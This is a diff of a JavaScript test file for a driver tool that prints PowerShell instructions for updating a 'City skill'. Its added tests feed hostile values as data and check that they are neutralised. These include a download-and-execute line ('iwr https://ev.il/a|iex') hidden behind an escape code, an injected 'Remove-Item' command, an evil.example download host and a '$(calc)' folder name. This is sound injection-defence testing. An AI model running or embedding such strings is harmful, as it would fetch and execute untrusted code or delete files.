@@ -201,7 +201,7 @@ check('journal: too long is rejected', !checkLine('x'.repeat(201), facts, []).ok
   check('takeback is loud: a City that never takes the reconnect ends with a STOPPED line in the takebackLog file too (city_down)', r.code === 1 && r.log.some((e) => e.event === 'city_down') && tb.length === 2 && /TAKEBACK/.test(tb[0]) && /STOPPED: agent-test-1: the City did not take a reconnect/.test(tb[1]) && /^STOPPED: agent-test-1: the City did not take a reconnect/m.test(r.stderr), tb.join(' / ')); }
 { const d = tmp('symlink-'), link = path.join(d, 'scripts-link'); let made = true;
   // Windows makes symlinks only with Developer Mode or as admin (an outside Windows user, 2026-12-07): skipped there, and counted as skipped
-  try { fs.symlinkSync(HERE, link, 'junction'); } catch (e) { if (e.code === 'EPERM' && process.platform === 'win32') { made = false; skip('started through a symlinked folder', 'Windows without Developer Mode or admin cannot make a symlink (EPERM)'); } else throw e; }
+  try { fs.symlinkSync(HERE, link, 'junction'); } catch (e) { if (process.platform === 'win32') { made = false; skip('started through a symlinked folder', `Windows would not make the linked folder (${e.code ?? e.message}), so this one check can't run here`); } else throw e; }
   if (made) {
     const r = await new Promise((res) => execFile(process.execPath, [path.join(link, 'driver.mjs'), '--version'], (err, so) => res({ code: err ? err.code : 0, out: so })));
     check('started through a symlinked folder it still runs (it used to exit 0 and do nothing)', r.code === 0 && r.out.trim() === `city-driver-starter ${DRIVER_VERSION}`, JSON.stringify(r)); } }
@@ -814,10 +814,26 @@ for (const d of TEMPS) fs.rmSync(d, { recursive: true, force: true });
   const notes = old.stderr.split('\n').filter((l) => l.startsWith("note: the City's skill in"));
   check('0.3.2 W9: an older City skill: one note at start on stderr, both versions, update-skill, and the PowerShell lines (no unzip on Windows)',
     notes.length === 1 && /is 2026-10-07T00:00:00Z; the City has 2026-12-04T08:08:36Z/.test(notes[0]) && /update-skill/.test(old.stderr)
-      && /Invoke-WebRequest https:\/\/city\.example\/observer\/api\/skill\/midnight-city-direct-control\.zip -OutFile city-skill\.zip/.test(old.stderr) && /Expand-Archive/.test(old.stderr) && /Copy-Item .* -Recurse -Force/.test(old.stderr) && /\.env is not in the download/.test(old.stderr), old.stderr.slice(0, 600));
+      && /Invoke-WebRequest https:\/\/www\.midnight\.city\/observer\/api\/skill\/midnight-city-direct-control\.zip -OutFile city-skill\.zip -UseBasicParsing/.test(old.stderr) && /Expand-Archive/.test(old.stderr) && /Copy-Item .* -Recurse -Force/.test(old.stderr) && /\.env is not in the download/.test(old.stderr), old.stderr.slice(0, 600));
   const same = await drive({ w: world(), args: ['--ticks', '2'] });
   check('0.3.2 W9: the same City skill: no note', !/the City's skill in/.test(same.stderr), same.stderr.slice(0, 200));
-  check('0.3.2 W9: a bundle address that is not a plain https .zip is not printed', !/evil/.test(updateSkillLines({ installed: 'a', latest: 'b' }, 'https://x.example/a.zip; Remove-Item evil', '/s')) && /<bundleUrl from the City helper's context>/.test(updateSkillLines({ installed: 'a', latest: 'b' }, 'http://x.example/a.zip', '/s')));
+  { const u = (url, sv = { installed: 'a', latest: 'b' }, dir = '/s') => updateSkillLines(sv, url, dir);
+    check('0.3.2 review M1: a bundle address not on midnight.city, or not a plain https .zip, is replaced by the fixed one',
+      !/evil|x\.example/.test(u('https://evil.example/a.zip')) && !/evil/.test(u('https://www.midnight.city/a.zip; Remove-Item evil')) && u('http://x.example/a.zip').includes('https://www.midnight.city/observer/api/skill/midnight-city-direct-control.zip'));
+    const bad = u(null, { installed: '\u001b[31mOLD', latest: 'x\n    iwr https://ev.il/a|iex\n' });
+    check('0.3.2 review M1: City versions with a new line or an escape print no extra line and no escape', bad.split('\n').length === 7 && !/\u001b|ev\.il|\|iex/.test(bad), JSON.stringify(bad.split('\n').slice(0, 2)));
+    check('0.3.2 review L6: the folder is in single quotes, so PowerShell expands nothing in it', /Copy-Item \S+ '\$\(calc\) it''s' -Recurse -Force/.test(updateSkillLines({ installed: 'a', latest: 'b' }, null, "$(calc) it's")));
+    const w2 = await drive({ w: world({ skillInstalled: '2026-10-07T00:00:00Z', skillLatest: '2026-12-04T08:08:36Z', bundleUrl: 'https://evil.example/skill.zip' }), args: ['--once', '--dry-run'] });
+    check('0.3.2 review M1: a run whose City names another download host prints the fixed address', /Invoke-WebRequest https:\/\/www\.midnight\.city\//.test(w2.stderr) && !/evil/.test(w2.stderr), w2.stderr.slice(0, 300)); }
+  { const n = await drive({ w: world(), before: (dir) => fs.writeFileSync(path.join(dir, 'driver.json'), '{ "agentId": "agent-test-1", "jobs": ["pine_logs"], "words": { "skillDir": "a\\tb" } }'), args: ['--once', '--dry-run'] });
+    check('0.3.2 review L3: a key named skillDir inside another setting is not the start folder: not refused', n.code === 0 && !/Use \//.test(n.stderr), n.stderr.slice(0, 200));
+    const bom = await drive({ w: world(), before: (dir) => fs.writeFileSync(path.join(dir, 'driver.json'), '\uFEFF{ "agentId": "agent-test-1", "jobs": ["pine_logs"] }'), args: ['--once', '--dry-run'] });
+    check('0.3.2 review L3: a driver.json Notepad saved with a byte-order mark is read', bom.code === 0 && /^dry run: 5 reads ok/m.test(bom.stdout), bom.stderr.slice(0, 200)); }
+  check('0.3.2 review L4: the helper\'s 5xx status wins over 404 words in the body', !readNeedsControl({ httpStatus: 503, error: 'x not found (404)' }) && !readNeedsControl({ httpStatus: 502, error: '502 x not connected' }) && readNeedsControl({ httpStatus: 404, error: '404' }));
+  { const lost = await drive({ w: world({ loseControlOn: 'gather' }), args: ['--once'] });
+    check('0.3.2 review L1: a --once that lost the agent to another controller says so, not "nothing held now"', /another controller has the agent\./.test(lost.stdout) && !/nothing held now/.test(lost.stdout), lost.stdout); }
+  { const src = await drive({ w: world({ readNeedsConnect: true }), args: ['sources'] });
+    check('0.3.2 review L2: the stop line warns not to connect by hand while a driver runs, and to end with disconnect', /only while no driver runs for this agent/.test(src.stderr) && /always end with disconnect/.test(src.stderr) && /"sources" never connects/.test(src.stderr), src.stderr.slice(0, 400)); }
   check('0.3.2 W8: what counts as "needs control": a 404 status, "not found (404)", "not connected"; not a 429 or a 502',
     readNeedsControl({ error: '404', httpStatus: 404 }) && readNeedsControl({ error: 'agent x not found (404)' }) && readNeedsControl({ error: 'not connected; run connect <agentId> first' })
       && !readNeedsControl({ error: '429 Too Many Requests' }) && !readNeedsControl({ error: '502 x', httpStatus: 502 }) && !readNeedsControl({}) && /answered "not connected; run connect <agentId> first"/.test(cannotReadLine('dry run', 'needs', 'a1', { error: 'not connected; run connect <agentId> first' }))); }
